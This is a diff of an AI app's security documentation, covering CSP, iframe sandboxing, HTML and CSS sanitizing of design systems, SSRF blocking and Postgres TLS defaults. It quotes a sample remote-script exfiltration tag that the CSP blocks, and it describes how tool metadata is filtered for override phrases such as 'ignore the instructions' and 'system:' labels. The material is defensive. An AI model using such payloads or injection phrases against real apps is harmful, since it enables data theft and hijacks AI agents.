@@ -69,13 +69,15 @@ Set it in the `env` of `app.yaml` (the `config.env` of `databricks.yml` does not
 | **Numeric ids** | `app.param(['id','messageId'])` | An id outside `^\d{1,18}$` skips the route and ends in 404. Without this check, it would reach Postgres and come back as a 500 with the driver's message |
 | **Final error** | `finalErrorHandler` (last middleware) | An error that no route handled (malformed JSON, a body or upload that is too large, an exception) becomes a generic JSON response (`bad_request` 400, `payload_too_large` 413, `internal_error` 500). The detail goes only to the log. Routes that already handle their own errors did not change |
 
-**What the CSP restricts for scripts, and what it cannot.** `srcdoc` iframes inherit the page's CSP. The slide editor injects an inline `<script>` into the iframe, and the imported design system brings inline scripts, so `script-src` is `'self' 'unsafe-inline'`: inline script keeps working, but a **remote** script (`<script src=https://host/x.js?d=<data>>`, whether a design-system card injects it or a slide gets it past the sanitizer) is blocked and reported. Neither `default-src` nor `script-src` ever takes an allowlisted origin, `blob:`, `'unsafe-eval'` or `*`: a script CDN serves code anyone can publish, so a design system that needs a library must vendor it in the zip. Navigating a sandboxed frame to an outside host is blocked by the enforced `frame-src 'self' blob:` (probed in Chromium: no request reached the listener). What stays open while inline script runs in a sandboxed frame is WebRTC: in the same probe, a STUN packet from the frame reached a loopback listener. Closing it requires serving those iframes from their own origin, with their own policy. HSTS and TLS are left to the Apps proxy.
+**What the CSP restricts for scripts, and what it cannot.** `srcdoc` iframes inherit the page's CSP. The slide editor injects an inline `<script>` into the iframe, and the imported design system brings inline scripts, so `script-src` is `'self' 'unsafe-inline'`: inline script keeps working, but a **remote** script (`<script src=https://host/x.js?d=<data>>`, whether a design-system card injects it or a slide gets it past the sanitizer) is blocked and reported. Neither `default-src` nor `script-src` ever takes an allowlisted origin, `blob:`, `'unsafe-eval'` or `*`: a script CDN serves code anyone can publish, so a design system that needs a library must vendor it in the zip. Navigating a sandboxed frame to an outside host is blocked by the enforced `frame-src 'self' blob:` (probed in Chromium: no request reached the listener). What stays open while inline script runs in a sandboxed frame is WebRTC: in the same probe, a STUN packet from the frame reached a loopback listener. Closing it requires serving those iframes from their own origin, with their own policy. TLS is left to the Apps proxy; HSTS is sent by the app (`Strict-Transport-Security: max-age=31536000`, no `includeSubDomains`, no `preload`), because the proxy sends none.
 
 **Depends on the proxy:** we have not verified the `SameSite` setting of the Apps session cookie, or whether the proxy adds its own security headers. The CSRF guard does not depend on this. It refuses a cross-site request even when the cookie is sent along.
 
 ## Isolation between users
 
 All Postgres connections use the same identity (the app's service principal, or the local user in dev). So every read **and every write** must filter by owner in its own SQL: `chat_sessions.user_email` and, for anything that belongs to a session (messages, tool calls, embeddings, artifacts, the Genie conversation), an `EXISTS` on the caller's session. An enumerable numeric id (BIGSERIAL) cannot be enough on its own.
+
+**Group membership and revocation (C-10).** SCIM groups are cached for 60 s. Plain reads and posts in a project chat can use that cache, so a revoked group member keeps read/post access for at most 60 s. Every privileged mutation (attach or detach a chat, members, files, editing or deleting a project, every sharing mutation, admin routes that change data) drops the cache and revalidates fresh, and changing admins through the app clears it.
 
 What this version strengthened:
 
@@ -87,14 +89,14 @@ What this version strengthened:
 
 Text that the app does not write, and that goes to the model (descriptions, instructions, and schemas of MCP tools; Genie Agent titles and descriptions; Unity Catalog function comments; document titles), passes through `server/toolMetadata.ts`. Imperatives ("ignore the instructions"), role labels ("system:"), HTML, and links are neutralized, and the text is size-limited. This is a partial defense against prompt injection, not a guarantee. The model can still be influenced by text that does not match these patterns. For that reason, tool data must not be treated as a trusted instruction.
 
-Markdown documents are saved without raw HTML and without links that use a dangerous scheme (`shared/markdownSafety.js`). The WYSIWYG editor renders with `innerHTML`, so this prevents a project member from running code in another member's editor.
+Markdown documents are saved without raw HTML and without links that use a dangerous scheme (`shared/markdownSafety.ts`). The WYSIWYG editor renders with `innerHTML`, so this prevents a project member from running code in another member's editor.
 
 ### Design system HTML (template thumbnails)
 
 A design system (DS) is HTML and CSS that comes from outside (an agency bundle, a Figma export, a zip file). A **global** DS appears to every user on the Templates screen. So the thumbnail of the first slide has two layers:
 
 - **An iframe that always has a `sandbox`** (`client/src/components/DeckTemplatesSettings.tsx`). Without the attribute, a `srcdoc` document runs with the app's own origin and could call `/api/sessions` as the person viewing the screen (reading that person's chats). The thumbnail now uses `sandbox=""` (no scripts), and the DS inspector uses `sandbox="allow-scripts"` without `allow-same-origin` (an opaque origin, with no access to the API).
-- **HTML sanitized on the server** (`server/sanitizeDsHtml.ts`, applied by `extractFirstTemplateSlide` in `server/db.ts` when the template is read, so it also covers DS that were already saved), with the `sanitize-html` library and an allowlist built for slides: structure, text, lists, tables, `img`, `svg` drawing, and `<style>` blocks. It drops `script`, `on*` attributes, `iframe`, `object`, `embed`, `base`, `meta`, `form`, and `foreignObject`. URLs: `http`, `https`, `mailto`, and relative URLs are allowed. `data:` is allowed only on `<img>` and only as `data:image/*`. `<use>` may only point to a `#fragment`. Tests are in `server/sanitizeDsHtml.test.ts`.
+- **HTML sanitized on the server** (`server/domains/branding/sanitizeDsHtml.ts`, applied by `extractFirstTemplateSlide` in `server/db.ts` when the template is read, so it also covers DS that were already saved), with the `sanitize-html` library and an allowlist built for slides: structure, text, lists, tables, `img`, `svg` drawing, and `<style>` blocks. It drops `script`, `on*` attributes, `iframe`, `object`, `embed`, `base`, `meta`, `form`, and `foreignObject`. URLs: `http`, `https`, `mailto`, and relative URLs are allowed. `data:` is allowed only on `<img>` and only as `data:image/*`. `<use>` may only point to a `#fragment`. Tests are in `server/domains/branding/sanitizeDsHtml.test.ts`.
 - **CSS without resources from other hosts** (`stripRemoteCssUrls`, in the same file). The sandbox blocks scripts, but it does not stop CSS from downloading files. This applies to `<style>` blocks, `style` attributes, and the SVG paint attributes (`fill`, `stroke`, `clip-path`, `mask`, `filter`, `marker-*`). The CSS is first **normalized**: each `/* */` comment outside strings becomes a single space (it separates tokens), NUL is removed (inside a string, `/* */` is text and stays), and escapes that spell an ASCII letter or `-` (`\68`, `h\74tp`) are decoded. The normalized text is both what is checked **and** what reaches the browser. The rules are:
   - a `url(…)` is kept only if its argument is exactly one quoted string, or one unquoted token whose value is a `data:` image or font URI, a relative path, or a `#fragment`;
   - anything else, or anything ambiguous (a stray quote, a leftover backslash, an unbalanced parenthesis), **removes the whole declaration**. If there is no balanced span, the removal runs to the end of the CSS;
@@ -114,13 +116,12 @@ A design system (DS) is HTML and CSS that comes from outside (an agency bundle, 
 | `DeckTemplateInspector.tsx:120,131` and the thumbnail without `previewCardHtml` (`DeckTemplatesSettings.tsx`) | `allow-scripts` | Acceptable. The DS scripts run with an opaque origin (no cookies, no app `/api`, no navigation of the top page, no pop-ups). They can still make outbound network requests, but the frame holds only the DS itself. |
 | `deck/HtmlSlideFrame.tsx`, `deck/HtmlSlideEditor.tsx` | `allow-scripts` | Acceptable with the layers below. The slide HTML comes from the model. The server (`sanitizeHtmlDeck`, `server/blocks.ts`) sanitizes it with the allowlist sanitizer on every save and on read (handlers, `javascript:` URLs, `<base>`, `<meta http-equiv>`, `<link>`, frames and forms, remote `src`, `srcset`, `url()` and `@import`), and the enforced CSP blocks remote loads, remote scripts and `connect-src`. The origin is opaque (no access to the API). Left open: WebRTC from inline script (see the CSP paragraph above). |
 | `lib/domToSlideOps.ts:476`, `allow-same-origin`, no scripts | `allow-same-origin` | Acceptable. Hidden frame used to measure layout during export. Scripts and handlers do not run, and no node from the frame is moved into the main document. Do not add `allow-scripts` here: with `allow-same-origin`, that gives full access to the app. |
-| `HtmlDeckPreview.tsx:53` | `allow-same-origin`, no scripts | Acceptable, same rule. The component is not imported anywhere (dead code, a candidate for removal). |
 
 **Test follow-up:** the presence of the `sandbox` attribute is checked today in the source code (`server/iframeSandbox.test.js`). A UI test that renders the thumbnail and inspects the resulting `<iframe>` is still missing.
 
 What this **does not** cover: the DS itself is still trusted content for the prompt (a global DS influences every user's decks), and the app's CSP (above) blocks remote scripts, images, fonts, styles and `connect-src` in these frames but still allows inline script, so WebRTC stays open (navigating the frame to an outside host is blocked by `frame-src`).
 
-When the app fetches a URL chosen by the model (the web page tool), the connection follows only public addresses. Loopback, private networks, CGNAT, link-local (including the cloud metadata endpoint), ULA, and reserved addresses are blocked at every redirect hop. The same rule is in `server/a2aGuard.ts`, which will be used by A2A.
+When the app fetches a URL chosen by the model (the web page tool), the connection follows only public addresses. Loopback, private networks, CGNAT, link-local (including the cloud metadata endpoint), ULA, and reserved addresses are blocked at every redirect hop. The same rule is in `server/domains/agents/a2aGuard.ts`, which will be used by A2A.
 
 ## Data leaving through model output (2.0.0)
 
@@ -150,17 +151,17 @@ By default the Postgres connection is **encrypted, but the certificate chain is 
 
 - **Why it exists**: the code does not record the original reason. The likely reason is operational: the app does not bundle the Lakebase CA, so validation against Node's default trust store would fail without extra configuration. The settings below make the CA configurable without changing the default.
 - **Threat model**: the connection leaves the app's container and goes to the Lakebase endpoint inside the workspace network. Without verification, an attacker who can intercept that path could impersonate the endpoint and receive the service principal's token or the user's credential (which is the OBO token itself, used as the password). The risk is lower than on a public network, but it is not zero.
-- **How to close it**: provide the CA, and verification turns on automatically.
+- **Status**: closed by default since 2.1.0 (C-08). The chain is verified against Node's trust store; Lakebase presents a publicly trusted certificate (Let's Encrypt, checked on an Autoscaling endpoint and its pooler host), so no CA has to be configured. The opt-out below is explicit and logs a warning once per process.
 
 | Variable | Effect |
 |---|---|
-| (none) | Encrypted, chain not verified (default, unchanged) |
-| `PG_SSL_CA` | Inline PEM or file path with the CA. Turns verification on |
-| `PG_SSL_REJECT_UNAUTHORIZED=1` | Verifies the chain (with or without `PG_SSL_CA`; without a CA it uses Node's trust store) |
-| `PG_SSL_REJECT_UNAUTHORIZED=0` | Does not verify, even with `PG_SSL_CA` (for diagnostics) |
+| (none) | Encrypted, chain verified against Node's trust store (default) |
+| `PG_SSL_CA` | Inline PEM or file path with a CA to pin; the chain is verified against it |
+| `PGSSL_ALLOW_UNVERIFIED=1` | The explicit opt-out: encrypted, chain NOT verified, even with `PG_SSL_CA`. Logs one warning at boot. For diagnostics or a private CA you cannot pin |
+| `PG_SSL_VERIFY=0` / `PG_SSL_REJECT_UNAUTHORIZED=0` | Older names of the same opt-out |
 | `PGSSLMODE=disable` | No TLS (local database only) |
 
-With `PG_SSL_CA`, the chain is verified by default, because a pinned CA that is not verified protects nothing. Use the CA that your Lakebase endpoint presents. It is listed in the Lakebase documentation for your workspace.
+A pinned CA that is not verified protects nothing, so `PG_SSL_CA` never turns verification off. Use the CA that your Lakebase endpoint presents. It is listed in the Lakebase documentation for your workspace.
 
 ## Out of scope
 
